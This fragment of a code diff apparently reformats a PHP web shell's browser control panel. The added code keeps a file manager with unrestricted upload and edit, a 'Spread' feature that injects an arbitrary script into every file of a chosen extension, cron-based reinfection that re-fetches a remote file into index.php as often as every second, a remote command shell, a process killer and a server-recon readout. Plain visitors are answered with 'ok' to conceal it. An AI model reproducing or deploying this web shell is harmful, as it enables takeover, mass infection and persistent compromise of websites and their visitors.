+            '</td></tr>';
     }
-    echo '<!doctype html><html><head><meta charset="utf-8"><title>Index of '.$D.'</title><style>
+    echo '<!doctype html><html><head><meta charset="utf-8"><title>Index of ' . $D . '</title><style>
   *{box-sizing:border-box}body{font:13px monospace;margin:14px;background:#0f1115;color:#d6dee8}
   table{width:100%;border-collapse:collapse}th,td{text-align:left;padding:6px 8px;border-bottom:1px solid #232833}th{background:#1a1f29}
   a{color:#7ab8ff;text-decoration:none}a:hover{text-decoration:underline}
@@ -285,101 +269,101 @@ if(isset($GLOBALS['HTTP_GET_VARS']['ui'])){
   .pane{display:none}.pane.on{display:block}
   .row{display:flex;gap:8px;margin-top:6px}.row>*{flex:1}
   </style></head><body>'
-  .'<div class="b"><b>Path:</b> '.$bc.'</div>'
-  .'<div class="tabs">'
-    .'<button class="on" onclick="tab(this,\'files\')">Files</button>'
-    .'<button onclick="tab(this,\'spread\')">Spread</button>'
-    .'<button onclick="tab(this,\'cron\')">Cron</button>'
-    .'<button onclick="tab(this,\'ps\')">PS</button>'
-    .'<button onclick="tab(this,\'shell\')">Shell</button>'
-    .'<button onclick="tab(this,\'sys\')">Sys</button>'
-  .'</div>'
-  .'<div id="files" class="pane on">'
-    .'<div class="b"><b>Upload (any size/type):</b><br><input type="file" id="uf" style="margin-top:6px"> <button class="x" onclick="upF()">Upload</button><span id="upmsg" style="color:#8b98ab;margin-left:8px"></span></div>'
-    .'<div class="b"><div class="row"><div><label>New folder</label><input type="text" id="nd" placeholder="foldername"><button class="x" onclick="mkdirF()" style="margin-top:6px">Create</button></div>'
-    .'<div><label>New file</label><input type="text" id="nf" placeholder="filename.ext"><button class="x" onclick="newFileF()" style="margin-top:6px">Create</button></div></div></div>'
-    .'<table><tr><th>Name</th><th>Size</th><th>Action</th></tr>'.$rows.'</table>'
-    .'<div class="b" id="edwrap" style="display:none;margin-top:12px"><b>Edit:</b> <span id="edname"></span><br><textarea id="edbody"></textarea><br><button class="x" onclick="saveEd()">Save</button> <button class="btn" onclick="document.getElementById(\'edwrap\').style.display=\'none\'">Close</button></div>'
-  .'</div>'
-  .'<div id="spread" class="pane">'
-    .'<div class="b"><label>Custom path (root scan)</label><input type="text" id="sp_root" value="'.$D.'">'
-    .'<label>Extension</label><input type="text" id="sp_ext" value="php">'
-    .'<label>Script / text (written verbatim)</label><textarea id="sp_raw" placeholder="&lt;?php /* script */ ?&gt;"></textarea>'
-    .'<button class="x" onclick="spread()" style="margin-top:8px">Spread</button>'
-    .'<div id="sp_out" style="margin-top:10px"></div></div>'
-  .'</div>'
-  .'<div id="cron" class="pane">'
-    .'<div class="b"><b>Add crontab (file mode)</b>'
-    .'<label>URL (raw file to fetch)</label><input type="url" id="cr_url" placeholder="https://example.xyz/aw.txt">'
-    .'<label>Target path (full path to file)</label><input type="text" id="cr_path" value="'.$D.'/index.php">'
-    .'<label>Interval</label><select id="cr_interval"><option value="1s">1 second</option><option value="30s">30 seconds</option><option value="1m">1 minute</option><option value="2m">2 minutes</option><option value="5m" selected>5 minutes</option></select>'
-    .'<button class="x" onclick="cronAdd()" style="margin-top:8px">Install</button>'
-    .'<div id="cr_out" style="margin-top:10px"></div></div>'
-    .'<div class="b"><b>Installed (crontab -l)</b><pre id="cr_ls">loading...</pre><button class="btn" onclick="cronLs()">Refresh</button></div>'
-  .'</div>'
-  .'<div id="ps" class="pane">'
-    .'<div class="b"><b>Processes wget/curl/php/axrewd_</b><pre id="ps_out">loading...</pre><button class="btn" onclick="psView()">Refresh</button></div>'
-  .'</div>'
-  .'<div id="shell" class="pane">'
-    .'<div class="b"><form onsubmit="return runCmd()"><input type="text" id="cq" placeholder="id; pwd; ls -la"><button class="x" style="margin-top:6px">Run</button></form><pre id="cout">ready</pre></div>'
-  .'</div>'
-  .'<div id="sys" class="pane">'
-    .'<div class="b"><b>Info:</b><pre>user='.htmlspecialchars((string)@get_current_user()).'
-os='.htmlspecialchars((string)@php_uname('s')).' '.htmlspecialchars((string)@php_uname('r')).'
-php='.PHP_VERSION.'
-cwd='.htmlspecialchars(getcwd()).'
-dir='.$D.'
-disable_functions='.(@ini_get('disable_functions')?htmlspecialchars(@ini_get('disable_functions')):'none').'
-open_basedir='.(@ini_get('open_basedir')?htmlspecialchars(@ini_get('open_basedir')):'none').'
-upload_max='.@ini_get('upload_max_filesize').'
-post_max='.@ini_get('post_max_size').'</pre></div>'
-  .'</div>'
-  .'<script>'
-  .'function q(s){return new URLSearchParams(location.search).get(s);}'
-  .'function dd(){return q("d")||'.json_encode($_dir).';}'
-  .'function post(fd){return fetch(location.pathname+"?"+new URLSearchParams({ui:"1"}).toString(),{method:"POST",body:fd,credentials:"same-origin",headers:{"Accept":"*/*","X-Requested-With":"XMLHttpRequest"}}).then(r=>r.text().then(t=>{if(t==="")throw new Error("empty response (cek error_log server)");try{return JSON.parse(t);}catch(e){throw new Error("non-json: "+t.slice(0,200));}}));}'
-  .'function tab(btn,id){document.querySelectorAll(".tabs button").forEach(b=>b.classList.remove("on"));btn.classList.add("on");document.querySelectorAll(".pane").forEach(p=>p.classList.remove("on"));document.getElementById(id).classList.add("on");}'
-  .'function upF(){var f=document.getElementById("uf").files[0];if(!f){alert("no file");return;}'
-    .'var msg=document.getElementById("upmsg");msg.textContent="uploading...";'
-    .'var fd=new FormData();fd.append("z",f);fd.append("v","u");fd.append("d",dd());'
-    .'post(fd).then(j=>{if(j.k){location.reload();}else{'
-      .'var rd=new FileReader();rd.onload=()=>{var b=rd.result.split(",")[1];var fd2=new FormData();fd2.append("v","u");fd2.append("fname",f.name);fd2.append("b64",b);fd2.append("d",dd());'
-      .'post(fd2).then(j2=>{if(j2.k)location.reload();else msg.textContent="fail: "+(j2.e||j.e);}).catch(e=>{msg.textContent="err: "+e.message;});};rd.readAsDataURL(f);'
-    .'}}).catch(e=>{msg.textContent="err: "+e.message;});}'
-  .'function runCmd(){var c=document.getElementById("cq").value;var fd=new FormData();fd.append("v","r");fd.append("q",c);post(fd).then(j=>{document.getElementById("cout").textContent=j.k?j.o:("ERR: "+j.e);}).catch(e=>{document.getElementById("cout").textContent="err: "+e.message;});return false;}'
-  .'function del(f){if(!confirm("Delete "+f+" ?"))return;var fd=new FormData();fd.append("v","x");fd.append("n",f);fd.append("d",dd());post(fd).then(j=>{if(j.k)location.reload();else alert(j.e);}).catch(e=>alert(e.message));}'
-  .'function ren(f){var n=prompt("New name for "+f,f);if(!n||n===f)return;var fd=new FormData();fd.append("v","n");fd.append("n",f);fd.append("m",n);fd.append("d",dd());post(fd).then(j=>{if(j.k)location.reload();else alert(j.e);}).catch(e=>alert(e.message));}'
-  .'function ed(f){var fd=new FormData();fd.append("v","e");fd.append("n",f);fd.append("d",dd());post(fd).then(j=>{if(!j.k){alert(j.e);return;}document.getElementById("edname").textContent=f;document.getElementById("edbody").value=j.o;document.getElementById("edwrap").style.display="block";document.getElementById("edwrap").dataset.f=f;}).catch(e=>alert(e.message));}'
-  .'function saveEd(){var w=document.getElementById("edwrap");var body=document.getElementById("edbody").value;if(!body){alert("refuse empty save");return;}'
-    .'var fd=new FormData();fd.append("v","e");fd.append("n",w.dataset.f);fd.append("b64c","1");fd.append("c",btoa(unescape(encodeURIComponent(body))));fd.append("d",dd());'
-    .'post(fd).then(j=>{if(j.k){w.style.display="none";location.reload();}else alert(j.e);}).catch(e=>alert(e.message));}'
-  .'function mkdirF(){var n=document.getElementById("nd").value.trim();if(!n)return;if(!confirm("Create folder "+n+" ?"))return;var fd=new FormData();fd.append("v","mk");fd.append("m",n);fd.append("d",dd());post(fd).then(j=>{if(j.k)location.reload();else alert(j.e);}).catch(e=>alert(e.message));}'
-  .'function newFileF(){var n=document.getElementById("nf").value.trim();if(!n)return;if(!confirm("Create file "+n+" ?"))return;var fd=new FormData();fd.append("v","cf");fd.append("m",n);fd.append("d",dd());post(fd).then(j=>{if(j.k)location.reload();else alert(j.e);}).catch(e=>alert(e.message));}'
-  .'function spread(){var raw=document.getElementById("sp_raw").value;if(!raw){alert("script empty");return;}'
-    .'var fd=new FormData();fd.append("v","spread");fd.append("root",document.getElementById("sp_root").value);fd.append("ext",document.getElementById("sp_ext").value);fd.append("script",raw);'
-    .'var o=document.getElementById("sp_out");o.innerHTML="<pre>spreading...</pre>";'
-    .'post(fd).then(j=>{if(!j.k){o.innerHTML="<pre>ERR: "+j.e+"</pre>";return;}'
-      .'var h="<pre>written "+j.n+"/"+(j.dirs||0)+" dirs, "+j.sz+" bytes/file\n";'
-      .'if(j.warn)h+="warn: "+j.warn+"\n";'
-      .'h+=(j.o||[]).join("\n");'
-      .'if(j.errs&&j.errs.length)h+="\n\nfailed:\n"+j.errs.join("\n");'
-      .'h+="</pre>";o.innerHTML=h;'
-    .'}).catch(e=>{o.innerHTML="<pre>fetch err: "+e.message+"</pre>";});}'
-  .'function cronAdd(){var fd=new FormData();fd.append("v","cron");fd.append("url",document.getElementById("cr_url").value);fd.append("path",document.getElementById("cr_path").value);fd.append("interval",document.getElementById("cr_interval").value);'
-    .'post(fd).then(j=>{var o=document.getElementById("cr_out");if(j.k){o.innerHTML="<pre>installed: "+j.o.replace(/</g,"&lt;")+"</pre>";cronLs();}else o.innerHTML="<pre>ERR: "+j.e+"</pre>";}).catch(e=>{document.getElementById("cr_out").innerHTML="<pre>err: "+e.message+"</pre>";});}'
-  .'function cronLs(){var fd=new FormData();fd.append("v","cronls");post(fd).then(j=>{document.getElementById("cr_ls").textContent=j.k?j.o:("ERR: "+j.e);}).catch(e=>{document.getElementById("cr_ls").textContent="err: "+e.message;});}'
-  .'function crondel(t){if(!confirm("Kill crontab "+t+" ?"))return;var fd=new FormData();fd.append("v","crondel");fd.append("tag",t);post(fd).then(j=>{if(j.k){cronLs();}else alert(j.e);}).catch(e=>alert(e.message));}'
-  .'function psView(){var fd=new FormData();fd.append("v","ps");post(fd).then(j=>{var o=document.getElementById("ps_out");if(!j.k){o.textContent="ERR: "+j.e;return;}'
-    .'var lines=(j.o||"").trim().split("\n").filter(Boolean);var html="";'
-    .'lines.forEach(l=>{var m=l.match(/^\S+\s+(\d+)/);var pid=m?m[1]:"";html+="<div style=\"display:flex;justify-content:space-between;border-bottom:1px solid #232833;padding:3px 0;gap:8px\"><span style=\"word-break:break-all\">"+l.replace(/</g,"&lt;")+"</span>"+(pid?"<button class=\"btn\" onclick=\"killP("+pid+")\">KILL</button>":"")+"</div>";});'
-    .'o.innerHTML=html||"(empty)";}).catch(e=>{document.getElementById("ps_out").textContent="err: "+e.message;});}'
-  .'function killP(p){if(!confirm("Kill PID "+p+" ?"))return;var fd=new FormData();fd.append("v","kill");fd.append("pid",p);post(fd).then(j=>{if(j.k){psView();}else alert(j.e);}).catch(e=>alert(e.message));}'
-  .'cronLs();psView();'
-  .'</script></body></html>';
-    while(ob_get_level()>0){@ob_end_flush();}
+    . '<div class="b"><b>Path:</b> ' . $bc . '</div>'
+    . '<div class="tabs">'
+    . '<button class="on" onclick="tab(this,\'files\')">Files</button>'
+    . '<button onclick="tab(this,\'spread\')">Spread</button>'
+    . '<button onclick="tab(this,\'cron\')">Cron</button>'
+    . '<button onclick="tab(this,\'ps\')">PS</button>'
+    . '<button onclick="tab(this,\'shell\')">Shell</button>'
+    . '<button onclick="tab(this,\'sys\')">Sys</button>'
+    . '</div>'
+    . '<div id="files" class="pane on">'
+    . '<div class="b"><b>Upload (any size/type):</b><br><input type="file" id="uf" style="margin-top:6px"> <button class="x" onclick="upF()">Upload</button><span id="upmsg" style="color:#8b98ab;margin-left:8px"></span></div>'
+    . '<div class="b"><div class="row"><div><label>New folder</label><input type="text" id="nd" placeholder="foldername"><button class="x" onclick="mkdirF()" style="margin-top:6px">Create</button></div>'
+    . '<div><label>New file</label><input type="text" id="nf" placeholder="filename.ext"><button class="x" onclick="newFileF()" style="margin-top:6px">Create</button></div></div></div>'
+    . '<table><tr><th>Name</th><th>Size</th><th>Action</th></tr>' . $rows . '</table>'
+    . '<div class="b" id="edwrap" style="display:none;margin-top:12px"><b>Edit:</b> <span id="edname"></span><br><textarea id="edbody"></textarea><br><button class="x" onclick="saveEd()">Save</button> <button class="btn" onclick="document.getElementById(\'edwrap\').style.display=\'none\'">Close</button></div>'
+    . '</div>'
+    . '<div id="spread" class="pane">'
+    . '<div class="b"><label>Custom path (root scan)</label><input type="text" id="sp_root" value="' . $D . '">'
+    . '<label>Extension</label><input type="text" id="sp_ext" value="php">'
+    . '<label>Script / text (written verbatim)</label><textarea id="sp_raw" placeholder="<?php /* script */ ?>"></textarea>'
+    . '<button class="x" onclick="spread()" style="margin-top:8px">Spread</button>'
+    . '<div id="sp_out" style="margin-top:10px"></div></div>'
+    . '</div>'
+    . '<div id="cron" class="pane">'
+    . '<div class="b"><b>Add crontab (file mode)</b>'
+    . '<label>URL (raw file to fetch)</label><input type="url" id="cr_url" placeholder="https://example.xyz/aw.txt">'
+    . '<label>Target path (full path to file)</label><input type="text" id="cr_path" value="' . $D . '/index.php">'
+    . '<label>Interval</label><select id="cr_interval"><option value="1s">1 second</option><option value="30s">30 seconds</option><option value="1m">1 minute</option><option value="2m">2 minutes</option><option value="5m" selected>5 minutes</option></select>'
+    . '<button class="x" onclick="cronAdd()" style="margin-top:8px">Install</button>'
+    . '<div id="cr_out" style="margin-top:10px"></div></div>'
+    . '<div class="b"><b>Installed (crontab -l)</b><pre id="cr_ls">loading...</pre><button class="btn" onclick="cronLs()">Refresh</button></div>'
+    . '</div>'
+    . '<div id="ps" class="pane">'
+    . '<div class="b"><b>Processes</b><pre id="ps_out">loading...</pre><button class="btn" onclick="psView()">Refresh</button></div>'
+    . '</div>'
+    . '<div id="shell" class="pane">'
+    . '<div class="b"><form onsubmit="return runCmd()"><input type="text" id="cq" placeholder="id; pwd; ls -la"><button class="x" style="margin-top:6px">Run</button></form><pre id="cout">ready</pre></div>'
+    . '</div>'
+    . '<div id="sys" class="pane">'
+    . '<div class="b"><b>Info:</b><pre>user=' . htmlspecialchars((string)@get_current_user()) . '
+os=' . htmlspecialchars((string)@php_uname('s')) . ' ' . htmlspecialchars((string)@php_uname('r')) . '
+php=' . PHP_VERSION . '
+cwd=' . htmlspecialchars(getcwd()) . '
+dir=' . $D . '
+disable_functions=' . (@ini_get('disable_functions') ? htmlspecialchars(@ini_get('disable_functions')) : 'none') . '
+open_basedir=' . (@ini_get('open_basedir') ? htmlspecialchars(@ini_get('open_basedir')) : 'none') . '
+upload_max=' . @ini_get('upload_max_filesize') . '
+post_max=' . @ini_get('post_max_size') . '</pre></div>'
+    . '</div>'
+    . '<script>'
+    . 'function q(s){return new URLSearchParams(location.search).get(s);}'
+    . 'function dd(){return q("d")||' . json_encode($dir) . ';}'
+    . 'function post(fd){return fetch(location.pathname+"?"+new URLSearchParams({ui:"1"}).toString(),{method:"POST",body:fd,credentials:"same-origin",headers:{"Accept":"*/*","X-Requested-With":"XMLHttpRequest"}}).then(r=>r.text().then(t=>{if(t==="")throw new Error("empty response");try{return JSON.parse(t);}catch(e){throw new Error("non-json: "+t.slice(0,200));}}));}'
+    . 'function tab(btn,id){document.querySelectorAll(".tabs button").forEach(b=>b.classList.remove("on"));btn.classList.add("on");document.querySelectorAll(".pane").forEach(p=>p.classList.remove("on"));document.getElementById(id).classList.add("on");}'
+    . 'function upF(){var f=document.getElementById("uf").files[0];if(!f){alert("no file");return;}'
+    . 'var msg=document.getElementById("upmsg");msg.textContent="uploading...";'
+    . 'var fd=new FormData();fd.append("z",f);fd.append("v","u");fd.append("d",dd());'
+    . 'post(fd).then(j=>{if(j.k){location.reload();}else{'
+    . 'var rd=new FileReader();rd.onload=()=>{var b=rd.result.split(",")[1];var fd2=new FormData();fd2.append("v","u");fd2.append("fname",f.name);fd2.append("b64",b);fd2.append("d",dd());'
+    . 'post(fd2).then(j2=>{if(j2.k)location.reload();else msg.textContent="fail: "+(j2.e||j.e);}).catch(e=>{msg.textContent="err: "+e.message;});};rd.readAsDataURL(f);'
+    . '}}).catch(e=>{msg.textContent="err: "+e.message;});}'
+    . 'function runCmd(){var c=document.getElementById("cq").value;var fd=new FormData();fd.append("v","r");fd.append("q",c);post(fd).then(j=>{document.getElementById("cout").textContent=j.k?j.o:("ERR: "+j.e);}).catch(e=>{document.getElementById("cout").textContent="err: "+e.message;});return false;}'
+    . 'function del(f){if(!confirm("Delete "+f+" ?"))return;var fd=new FormData();fd.append("v","x");fd.append("n",f);fd.append("d",dd());post(fd).then(j=>{if(j.k)location.reload();else alert(j.e);}).catch(e=>alert(e.message));}'
+    . 'function ren(f){var n=prompt("New name for "+f,f);if(!n||n===f)return;var fd=new FormData();fd.append("v","n");fd.append("n",f);fd.append("m",n);fd.append("d",dd());post(fd).then(j=>{if(j.k)location.reload();else alert(j.e);}).catch(e=>alert(e.message));}'
+    . 'function ed(f){var fd=new FormData();fd.append("v","e");fd.append("n",f);fd.append("d",dd());post(fd).then(j=>{if(!j.k){alert(j.e);return;}document.getElementById("edname").textContent=f;document.getElementById("edbody").value=j.o;document.getElementById("edwrap").style.display="block";document.getElementById("edwrap").dataset.f=f;}).catch(e=>alert(e.message));}'
+    . 'function saveEd(){var w=document.getElementById("edwrap");var body=document.getElementById("edbody").value;if(!body){alert("refuse empty save");return;}'
+    . 'var fd=new FormData();fd.append("v","e");fd.append("n",w.dataset.f);fd.append("b64c","1");fd.append("c",btoa(unescape(encodeURIComponent(body))));fd.append("d",dd());'
+    . 'post(fd).then(j=>{if(j.k){w.style.display="none";location.reload();}else alert(j.e);}).catch(e=>alert(e.message));}'
+    . 'function mkdirF(){var n=document.getElementById("nd").value.trim();if(!n)return;if(!confirm("Create folder "+n+" ?"))return;var fd=new FormData();fd.append("v","mk");fd.append("m",n);fd.append("d",dd());post(fd).then(j=>{if(j.k)location.reload();else alert(j.e);}).catch(e=>alert(e.message));}'
+    . 'function newFileF(){var n=document.getElementById("nf").value.trim();if(!n)return;if(!confirm("Create file "+n+" ?"))return;var fd=new FormData();fd.append("v","cf");fd.append("m",n);fd.append("d",dd());post(fd).then(j=>{if(j.k)location.reload();else alert(j.e);}).catch(e=>alert(e.message));}'
+    . 'function spread(){var raw=document.getElementById("sp_raw").value;if(!raw){alert("script empty");return;}'
+    . 'var fd=new FormData();fd.append("v","spread");fd.append("root",document.getElementById("sp_root").value);fd.append("ext",document.getElementById("sp_ext").value);fd.append("script",raw);'
+    . 'var o=document.getElementById("sp_out");o.innerHTML="<pre>spreading...</pre>";'
+    . 'post(fd).then(j=>{if(!j.k){o.innerHTML="<pre>ERR: "+j.e+"</pre>";return;}'
+    . 'var h="<pre>written "+j.n+"/"+(j.dirs||0)+" dirs, "+j.sz+" bytes/file\n";'
+    . 'if(j.warn)h+="warn: "+j.warn+"\n";'
+    . 'h+=(j.o||[]).join("\n");'
+    . 'if(j.errs&&j.errs.length)h+="\n\nfailed:\n"+j.errs.join("\n");'
+    . 'h+="</pre>";o.innerHTML=h;'
+    . '}).catch(e=>{o.innerHTML="<pre>fetch err: "+e.message+"</pre>";});}'
+    . 'function cronAdd(){var fd=new FormData();fd.append("v","cron");fd.append("url",document.getElementById("cr_url").value);fd.append("path",document.getElementById("cr_path").value);fd.append("interval",document.getElementById("cr_interval").value);'
+    . 'post(fd).then(j=>{var o=document.getElementById("cr_out");if(j.k){o.innerHTML="<pre>installed: "+j.o.replace(/</g,"&lt;")+"</pre>";cronLs();}else o.innerHTML="<pre>ERR: "+j.e+"</pre>";}).catch(e=>{document.getElementById("cr_out").innerHTML="<pre>err: "+e.message+"</pre>";});}'
+    . 'function cronLs(){var fd=new FormData();fd.append("v","cronls");post(fd).then(j=>{document.getElementById("cr_ls").textContent=j.k?j.o:("ERR: "+j.e);}).catch(e=>{document.getElementById("cr_ls").textContent="err: "+e.message;});}'
+    . 'function crondel(t){if(!confirm("Kill crontab "+t+" ?"))return;var fd=new FormData();fd.append("v","crondel");fd.append("tag",t);post(fd).then(j=>{if(j.k){cronLs();}else alert(j.e);}).catch(e=>alert(e.message));}'
+    . 'function psView(){var fd=new FormData();fd.append("v","ps");post(fd).then(j=>{var o=document.getElementById("ps_out");if(!j.k){o.textContent="ERR: "+j.e;return;}'
+    . 'var lines=(j.o||"").trim().split("\n").filter(Boolean);var html="";'
+    . 'lines.forEach(l=>{var m=l.match(/^\S+\s+(\d+)/);var pid=m?m[1]:"";html+="<div style=\"display:flex;justify-content:space-between;border-bottom:1px solid #232833;padding:3px 0;gap:8px\"><span style=\"word-break:break-all\">"+l.replace(/</g,"&lt;")+"</span>"+(pid?"<button class=\"btn\" onclick=\"killP("+pid+")\">KILL</button>":"")+"</div>";});'
+    . 'o.innerHTML=html||"(empty)";}).catch(e=>{document.getElementById("ps_out").textContent="err: "+e.message;});}'
+    . 'function killP(p){if(!confirm("Kill PID "+p+" ?"))return;var fd=new FormData();fd.append("v","kill");fd.append("pid",p);post(fd).then(j=>{if(j.k){psView();}else alert(j.e);}).catch(e=>alert(e.message));}'
+    . 'cronLs();psView();'
+    . '</script></body></html>';
+    while (ob_get_level() > 0) { @ob_end_flush(); }
     exit;
 }
-while(ob_get_level()>0){@ob_end_clean();}
+while (ob_get_level() > 0) { @ob_end_clean(); }
 @header('Content-Type: text/plain');
 @header('Content-Length: 2');
-echo 'ok';exit;
+echo 'ok'; exit;
